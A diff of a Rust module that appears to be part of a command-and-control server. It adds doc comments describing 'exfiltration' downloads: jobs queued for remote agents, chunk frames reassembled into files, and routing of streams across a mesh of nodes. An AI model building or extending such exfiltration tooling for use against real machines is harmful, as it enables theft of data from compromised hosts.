@@ -1,6 +1,6 @@
-
-
-
+//! Download (exfiltration) wiring: jobs are created by the admin channel,
+//! the request travels to the agent as a control frame, and the resulting
+//! chunk frames are reassembled into the downloads directory.
 
 use std::sync::Arc;
 
@@ -10,7 +10,7 @@ use serde_json::{json, Value};
 
 use crate::AppState;
 
-
+/// Creates a job and queues the control frame for the agent.
 pub fn request(state: &AppState, agent: &str, path: &str, params: DownloadParams) -> DownloadInfo {
     let info = state.downloads.create(agent, path);
     tracing::info!(agent = %agent, download = info.id, path = %path, "download requested");
@@ -31,8 +31,8 @@ pub fn request(state: &AppState, agent: &str, path: &str, params: DownloadParams
 
 fn finalize_later(store: Arc<c2_download::DownloadStore>, id: u64) {
     tokio::task::spawn_blocking(move || match store.finalize(id) {
-        
-        
+        // Duplicate triggers (last chunk plus dl-end) also return Ok; only the
+        // pass that actually wrote the file is worth a line.
         Ok(info) if info.state == c2_download::DownloadState::Done => {
             if info.saved_path.is_some() {
                 tracing::info!(
@@ -49,8 +49,8 @@ fn finalize_later(store: Arc<c2_download::DownloadStore>, id: u64) {
     });
 }
 
-
-
+/// Handles an agent frame that belongs to the download subsystem.
+/// Returns `true` when the frame was consumed.
 pub fn route_frame(state: &AppState, agent: &str, value: &Value) -> bool {
     let kind = value.get("type").and_then(Value::as_str).unwrap_or("");
     if !matches!(kind, "dl-begin" | "dl-chunk" | "dl-end" | "dl-error") {
@@ -65,8 +65,8 @@ pub fn route_frame(state: &AppState, agent: &str, value: &Value) -> bool {
         .map(|info| info.agent == agent)
         .unwrap_or(false);
     if !owned {
-        
-        
+        // A helper node in the mesh: this chunk stream belongs to the head
+        // node that created the job, so forward it there.
         if let Some(head) = value.get("head").and_then(Value::as_str) {
             if let Some(mesh) = state.mesh.lock().expect("mesh").clone() {
                 if head != mesh.node {
@@ -130,8 +130,8 @@ pub fn route_frame(state: &AppState, agent: &str, value: &Value) -> bool {
         }
         "dl-end" => {
             finalize_later(state.downloads.clone(), id);
-            
-            
+            // A stripe can finish first; give the other node's parts a grace
+            // period before calling the transfer incomplete.
             let store = state.downloads.clone();
             tokio::spawn(async move {
                 tokio::time::sleep(std::time::Duration::from_secs(15)).await;
